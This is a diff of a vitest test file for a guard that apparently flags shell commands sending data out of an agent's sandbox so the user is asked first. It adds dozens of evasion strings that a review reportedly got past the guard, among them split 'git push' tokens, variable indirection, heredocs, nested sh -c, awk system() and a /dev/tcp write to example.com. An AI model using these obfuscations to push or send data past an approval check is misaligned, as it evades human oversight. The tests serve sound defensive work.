@@ -1,5 +1,5 @@
 import { expect, test } from 'vitest';
-import { isPlainPush, sendsSomething } from '../src/engine/guard.ts';
+import { sendsSomething } from '../src/engine/guard.ts';
 
 test.each([
   'git push',
@@ -60,8 +60,47 @@ test.each([
   'npm publish',
   'docker push x/y',
   'az repos pr create',
+  // What the review of a25765e got past the guard.
+  'g\\\nit push',
+  `git -c user.name='a status' push`,
+  `printf 'push origin main' | /usr/bin/xargs git`,
+  'env g\\\nit push',
+  `sh -c 'git -c "user.name=x status" push'`,
+  'P=push; npm $P',
+  'curl -K config https://example.com',
+  // And its neighbours.
+  'git -C "a b" push',
+  'git -C $X status',
+  'P=push; git $P',
+  'P=push; git "$P"',
+  `git $'\\x70ush'`,
+  'npm "$P"',
+  'curl $OPTIONS https://example.com',
+  'sh <<EOF\ngit push\nEOF',
+  'sh <<< "git push"',
+  'cat <<EOF\n$(git push)\nEOF',
+  'cat <<EOF | sh\nls\nEOF',
+  'sh < script.txt',
+  'echo "$(git push)"',
+  'echo "${X:-$(git push)}"',
+  'diff <(git push) x',
+  'case x in x) git push;; esac',
+  'f() { git "$@"; }; f push',
+  'find . -name x -exec git push \\;',
+  'timeout 5 git push',
+  'watch "git push"',
+  'xargs -I{} sh -c "git push {}"',
+  `env -S 'git push'`,
+  'echo x > /dev/tcp/example.com/80',
+  'git bisect run git push',
+  'git "push',
+  `sh -c 'sh -c "git push"'`,
+  '2>/dev/null git push',
+  'git>/dev/null push',
+  'time -p git push',
+  `awk 'BEGIN { system("git push") }'`,
 ])('asks before: %s', (command) => {
-  expect(sendsSomething(command)).toEqual(expect.any(String));
+  expect(sendsSomething(command)).not.toBeNull();
 });
 
 test.each([
@@ -83,29 +122,28 @@ test.each([
   'gh auth status',
   'ls src/push',
   'cat push.txt',
+  'git commit -m "Tell people to git push && npm publish"',
+  `git commit -F - <<'EOF'\nWe git push later\nEOF`,
+  'echo "then git push"',
+  'git -C "$DIR" status',
+  'grep -rn "git push" docs',
+  'npm run release',
+  'sh build.sh',
+  'cd "$DIR" && npm test',
+  'git log --format="%h %s" # git push',
+  'curl -fsSL "https://example.com/$ID"',
+  'find . -name "*.ts" -exec wc -l {} +',
+  'ls | xargs wc -l',
+  'node scripts/build.js',
+  'test $((1 + 2)) -eq 3',
   `git commit -m "$(cat <<'EOF'\nFix the warning\n\n* one\n- two\nEOF\n)"`,
 ])('does not ask because of: %s', (command) => {
   expect(sendsSomething(command)).toBeNull();
 });
 
-test('only a push and nothing else may leave the sandbox with one yes', () => {
-  for (const plain of ['git push', 'git push origin main', 'git push -u origin feature/a-b', 'git push --force-with-lease origin HEAD:main']) {
-    expect(isPlainPush(plain), plain).toBe(true);
-  }
-  for (const other of [
-    'git push && ./x.sh',
-    'git push; ls',
-    'git push\nls',
-    'git push $(ls)',
-    'git push "$X"',
-    'git push > x',
-    'git -c core.sshCommand=./x push',
-    'git push --receive-pack=./x origin',
-    'git push --rec=./x origin',
-    'git push --exec=./x origin',
-    'sh hidden.sh',
-    'git commit -m push',
-  ]) {
-    expect(isPlainPush(other), other).toBe(false);
-  }
+test('only what is certain is refused; the rest is for the user', () => {
+  const kind = (command: string) => sendsSomething(command)?.kind;
+  for (const command of ['git push', 'cd x && git push -f', `sh -c 'git push'`, 'ls $X; git push', 'git lfs push origin main']) expect(kind(command), command).toBe('push');
+  for (const command of ['gh pr create', 'gh api -X POST x', 'glab mr create']) expect(kind(command), command).toBe('post');
+  for (const command of ['git $X', 'curl -d x y', 'npm publish', 'ssh x']) expect(kind(command), command).toBe('maybe');
 });
